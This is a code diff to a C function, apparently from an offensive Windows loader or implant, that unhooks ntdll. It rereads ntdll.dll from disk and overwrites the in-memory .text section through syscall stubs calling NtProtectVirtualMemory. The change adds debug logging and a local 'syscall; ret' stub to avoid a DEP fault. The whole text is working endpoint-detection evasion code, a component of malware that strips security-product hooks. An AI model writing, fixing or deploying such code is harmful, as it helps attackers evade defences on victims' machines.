@@ -129,20 +129,23 @@ BOOL ZenkaiUnhookNtdll(void)
     long    lSize = 0;
     BOOL    bOk = FALSE;
 
-    if (!hNtdll || !GetModuleInfoFromHandle(hNtdll, NULL, wszPath)) return FALSE;
+    if (!hNtdll) { DBG("[!] unhook: ntdll handle null"); return FALSE; }
+    if (!GetModuleInfoFromHandle(hNtdll, NULL, wszPath)) { DBG("[!] unhook: module path failed"); return FALSE; }
 
-    if (!(fp = _wfopen(wszPath, L"rb"))) return FALSE;
-    if (fseek(fp, 0, SEEK_END) != 0) goto _DONE;
+    DBG("[i] unhook: ntdll path = %ws", wszPath);
+
+    if (!(fp = _wfopen(wszPath, L"rb"))) { DBG("[!] unhook: _wfopen failed"); return FALSE; }
+    if (fseek(fp, 0, SEEK_END) != 0) { DBG("[!] unhook: fseek end failed"); goto _DONE; }
     lSize = ftell(fp);
-    if (lSize <= 0) goto _DONE;
-    if (fseek(fp, 0, SEEK_SET) != 0) goto _DONE;
-    if (!(pFile = (PBYTE)malloc((size_t)lSize))) goto _DONE;
-    if (fread(pFile, 1, (size_t)lSize, fp) != (size_t)lSize) goto _DONE;
+    if (lSize <= 0) { DBG("[!] unhook: ftell = %ld", lSize); goto _DONE; }
+    if (fseek(fp, 0, SEEK_SET) != 0) { DBG("[!] unhook: fseek set failed"); goto _DONE; }
+    if (!(pFile = (PBYTE)malloc((size_t)lSize))) { DBG("[!] unhook: malloc failed"); goto _DONE; }
+    if (fread(pFile, 1, (size_t)lSize, fp) != (size_t)lSize) { DBG("[!] unhook: fread failed"); goto _DONE; }
 
     pDos = (IMAGE_DOS_HEADER*)pFile;
-    if (pDos->e_magic != IMAGE_DOS_SIGNATURE) goto _DONE;
+    if (pDos->e_magic != IMAGE_DOS_SIGNATURE) { DBG("[!] unhook: bad DOS magic"); goto _DONE; }
     pNt = (IMAGE_NT_HEADERS*)(pFile + pDos->e_lfanew);
-    if (pNt->Signature != IMAGE_NT_SIGNATURE) goto _DONE;
+    if (pNt->Signature != IMAGE_NT_SIGNATURE) { DBG("[!] unhook: bad NT signature"); goto _DONE; }
 
     pSec = IMAGE_FIRST_SECTION(pNt);
     for (i = 0; i < pNt->FileHeader.NumberOfSections; i++)
@@ -153,21 +156,50 @@ BOOL ZenkaiUnhookNtdll(void)
         dwSize = pSec[i].Misc.VirtualSize;
         dwRaw  = pSec[i].PointerToRawData;
 
+        if (dwSize > pSec[i].SizeOfRawData)
+            dwSize = pSec[i].SizeOfRawData;
+
         pVa   = (PVOID)((ULONG_PTR)hNtdll + dwRva);
         sSize = dwSize;
 
+        DBG("[i] unhook: .text rva=0x%X size=0x%X raw=0x%X", dwRva, dwSize, dwRaw);
+
         // RW -> copy fresh bytes -> RX. Never RWX.
-        INITIALIZE_SYSCALL(g_Syscalls.ntProtectVirtualMemory);
-        if (!NT_SUCCESS((NTSTATUS)INVOKE_SYSCALL(NtCurrentProcess(), &pVa, &sSize, PAGE_READWRITE, &uOld)))
-            goto _DONE;
+        //
+        // While ntdll .text is RW (not executable) we must NOT return into
+        // ntdll: the indirect RunSyscall stub jumps to a 'syscall' inside
+        // ntdll and the following 'ret' would DEP-fault. Use the local
+        // 'syscall; ret' (our own executable code) for these two calls and
+        // no stdio/DBG calls in between.
+        {
+            NTSTATUS st;
+            INITIALIZE_SYSCALL(g_Syscalls.ntProtectVirtualMemory);
+            st = (NTSTATUS)INVOKE_SYSCALL_LOCAL(NtCurrentProcess(), &pVa, &sSize, PAGE_READWRITE, &uOld);
+            if (!NT_SUCCESS(st))
+            {
+                DBG("[!] unhook: NtProtectVirtualMemory(RW) = 0x%08X", st);
+                goto _DONE;
+            }
+        }
         memcpy((PVOID)((ULONG_PTR)hNtdll + dwRva), pFile + dwRaw, dwSize);
         pVa   = (PVOID)((ULONG_PTR)hNtdll + dwRva);
         sSize = dwSize;
-        INITIALIZE_SYSCALL(g_Syscalls.ntProtectVirtualMemory);
-        (VOID)INVOKE_SYSCALL(NtCurrentProcess(), &pVa, &sSize, PAGE_EXECUTE_READ, &uOld);
+        {
+            NTSTATUS st2;
+            INITIALIZE_SYSCALL(g_Syscalls.ntProtectVirtualMemory);
+            st2 = (NTSTATUS)INVOKE_SYSCALL_LOCAL(NtCurrentProcess(), &pVa, &sSize, PAGE_EXECUTE_READ, &uOld);
+            if (!NT_SUCCESS(st2))
+            {
+                DBG("[!] unhook: NtProtectVirtualMemory(RX) = 0x%08X", st2);
+                goto _DONE;
+            }
+        }
+        DBG("[+] unhook: ntdll .text restored (%lu bytes)", dwSize);
         bOk = TRUE;
         break;
     }
+
+    if (!bOk) DBG("[!] unhook: .text section not found");
 
 _DONE:
     if (pFile) free(pFile);
